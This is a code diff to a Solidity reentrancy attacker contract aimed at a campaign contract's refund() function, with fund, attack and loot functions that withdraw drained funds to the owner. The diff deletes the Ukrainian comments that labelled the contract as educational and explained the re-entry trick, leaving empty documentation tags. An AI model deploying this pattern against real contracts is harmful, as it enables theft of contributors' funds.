@@ -7,10 +7,9 @@ interface IRefundTarget {
     function refund(uint256 id) external;
 }
 
-/// @title ReentrancyAttacker
-/// @notice НАВЧАЛЬНИЙ контракт-атакувальник для демонстрації повторного входу в refund().
-/// @dev Робить власний (законний) внесок, а коли кампанія провалена, викликає refund(). У receive()
-///      повторно викликає refund(), поки на цільовому контракті вистачає коштів.
+/// @title 
+/// @notice
+/// @dev 
 contract ReentrancyAttacker {
     IRefundTarget public immutable target;
     uint256 public immutable campaignId;
@@ -24,13 +23,13 @@ contract ReentrancyAttacker {
         owner = msg.sender;
     }
 
-    /// @notice Законний внесок атакувальника в кампанію.
+    /// @notice
     function fund() external payable {
         deposited += msg.value;
         target.contribute{value: msg.value}(campaignId);
     }
 
-    /// @notice Починає атаку.
+    /// @notice
     function attack() external {
         target.refund(campaignId);
     }
@@ -42,7 +41,7 @@ contract ReentrancyAttacker {
         }
     }
 
-    /// @notice Забрати викрадене власнику.
+    /// @notice 
     function loot() external {
         require(msg.sender == owner, "owner only");
         (bool ok, ) = owner.call{value: address(this).balance}("");
